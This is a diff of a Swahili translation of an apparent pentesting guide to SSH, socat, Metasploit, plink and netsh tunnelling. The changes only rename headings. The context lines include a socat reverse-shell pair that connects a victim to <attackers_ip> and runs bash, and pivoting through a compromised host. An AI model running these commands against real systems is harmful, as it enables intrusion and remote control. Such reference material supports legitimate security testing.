@@ -43,7 +43,7 @@ Muunganisho wa picha wa SSH (X)
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### <span class="translation-source-anchor" id="remote-port2port"></span>Usambazaji wa Porti ya Mbali kwenda Porti nyingine
+### <span class="translation-source-anchor" id="remote-port2port"></span>Port2Port ya mbali
 
 Fungua porti mpya kwenye seva ya SSH --> Porti nyingine
 
@@ -57,7 +57,7 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### Porti kwenda porti nyingine
+### Port2Port
 
 Porti ya ndani --> Mashine iliyodukuliwa (SSH) --> Third_box:Port
 
@@ -162,7 +162,7 @@ sshuttle -D -r user@host 10.10.10.10 0/0 --ssh-cmd 'ssh -i ./id_rsa'
 
 `portfwd` ya Metasploit inasaidia uelekezaji wa ndani na wa mbali, huku moduli yake ya seva mbadala ya SOCKS ikikusudiwa kufanya kazi pamoja na njia za kipindi au `autoroute`, na husikiliza kwenye mlango 1080 kwa chaguo-msingi katika mifano hii.<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
 
-### Mlango hadi Mlango
+### Port2Port
 
 Mlango wa ndani --> Seva pangishi iliyoathiriwa (kipindi kinachotumika) --> Third_box:Port
 
@@ -475,7 +475,7 @@ attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
 victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 ```
 
-### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port
+### Port2Port
 
 ```bash
 socat TCP4-LISTEN:<lport>,fork TCP4:<redirect_ip>:<rport> &
@@ -552,7 +552,7 @@ echo y | plink.exe -l root -pw password [-P 2222] -R 9090:127.0.0.1:9090 10.11.0
 
 ## <span class="translation-source-anchor" id="windows-netsh"></span>netsh ya Windows
 
-### <span class="translation-source-anchor" id="port2port-3"></span>Port2Port
+### Port2Port
 
 Tumia muktadha wenye ruhusa zinazohitajika na seva pangishi unapounda au kubadilisha sheria endelevu za `portproxy`. Microsoft inaandika nyaraka za miundo ya kuongeza, kuonyesha na kufuta `v4tov4` inayotumika hapa chini.<sup>[[24]](#references)</sup>
 
